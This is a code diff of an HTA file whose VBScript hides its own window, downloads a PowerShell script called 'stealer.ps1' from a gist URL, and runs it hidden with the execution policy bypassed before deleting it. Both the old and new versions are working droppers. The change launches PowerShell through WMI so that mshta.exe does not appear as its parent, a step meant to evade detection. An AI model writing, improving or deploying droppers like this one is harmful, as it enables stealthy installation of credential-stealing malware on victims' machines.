@@ -1,6 +1,7 @@
 <html>
 <head>
 <title>.</title>
+
 <hta:application
     id="a"
     border="none"
@@ -13,61 +14,68 @@
 />
 
 <script language="VBScript">
+Option Explicit
+On Error Resume Next
+
+Dim service
+Dim startup
+Dim configuration
+Dim process
+Dim processId
+Dim result
+Dim psCommand
+Dim command
+
+' Make the HTA invisible.
 window.resizeTo 0, 0
 window.moveTo -2000, -2000
 
-On Error Resume Next
+' PowerShell downloads the PS1, executes it, and removes it afterward.
+psCommand = "$ErrorActionPreference='SilentlyContinue';" & _
+            "$ProgressPreference='SilentlyContinue';" & _
+            "[Net.ServicePointManager]::SecurityProtocol=" & _
+            "[Net.SecurityProtocolType]::Tls12;" & _
+            "$p=Join-Path $env:TEMP " & _
+            "(([Guid]::NewGuid().ToString('N'))+'.ps1');" & _
+            "try{" & _
+            "(New-Object Net.WebClient).DownloadFile(" & _
+            "'https://gist.githubusercontent.com/YURXX0/52534794fcc7657c910b52298a5fa9fb/raw/c11a9613aa06f990681e675c7cfab0e836197834/stealer.ps1',$p);" & _
+            "& $p" & _
+            "}finally{" & _
+            "Remove-Item -LiteralPath $p -Force " & _
+            "-ErrorAction SilentlyContinue" & _
+            "}"
 
-Const PS_URL = "https://gist.githubusercontent.com/YURXX0/52534794fcc7657c910b52298a5fa9fb/raw/c11a9613aa06f990681e675c7cfab0e836197834/stealer.ps1"
+command = Quote("C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe") & _
+          " -NoLogo -NoProfile -NonInteractive " & _
+          "-ExecutionPolicy Bypass -WindowStyle Hidden -Command " & _
+          Quote(psCommand)
 
-Dim sh, fso, http, stream
-Dim tempDirectory, psPath, command
+' Start PowerShell through WMI instead of directly from mshta.exe.
+Set service = GetObject("winmgmts:\\.\root\cimv2")
+Set startup = service.Get("Win32_ProcessStartup")
+Set configuration = startup.SpawnInstance_
 
-Set sh = CreateObject("WScript.Shell")
-Set fso = CreateObject("Scripting.FileSystemObject")
+configuration.ShowWindow = 0
 
-' Create a random temporary PS1 filename.
-tempDirectory = fso.GetSpecialFolder(2).Path
-psPath = fso.BuildPath(tempDirectory, fso.GetTempName() & ".ps1")
+Set process = service.Get("Win32_Process")
 
-' Download the original PS1 bytes without changing its encoding.
-Set http = CreateObject("MSXML2.ServerXMLHTTP.6.0")
-http.SetOption 2, 13056
-http.Open "GET", PS_URL, False
-http.Send
+processId = 0
+result = process.Create(command, Null, configuration, processId)
 
-If http.Status = 200 Then
-    Set stream = CreateObject("ADODB.Stream")
-    stream.Type = 1
-    stream.Open
-    stream.Write http.responseBody
-    stream.SaveToFile psPath, 2
-    stream.Close
+Set process = Nothing
+Set configuration = Nothing
+Set startup = Nothing
+Set service = Nothing
 
-    Set stream = Nothing
-    Set http = Nothing
-
-    ' Run directly without cmd.exe.
-    ' Window 0 hides PowerShell and True waits until the whole PS1 finishes.
-    command = "powershell.exe -NoLogo -NoProfile -NonInteractive " & _
-              "-ExecutionPolicy Bypass -WindowStyle Hidden -File " & _
-              Chr(34) & psPath & Chr(34)
-
-    sh.Run command, 0, True
-End If
-
-' Remove the temporary PS1 after PowerShell has completely finished.
-If fso.FileExists(psPath) Then
-    fso.DeleteFile psPath, True
-End If
-
-Set http = Nothing
-Set stream = Nothing
-Set fso = Nothing
-Set sh = Nothing
-
+' PowerShell continues independently after the HTA closes.
 window.close
+
+Function Quote(value)
+    Quote = Chr(34) & value & Chr(34)
+End Function
 </script>
 </head>
+
 <body></body>
 </html>
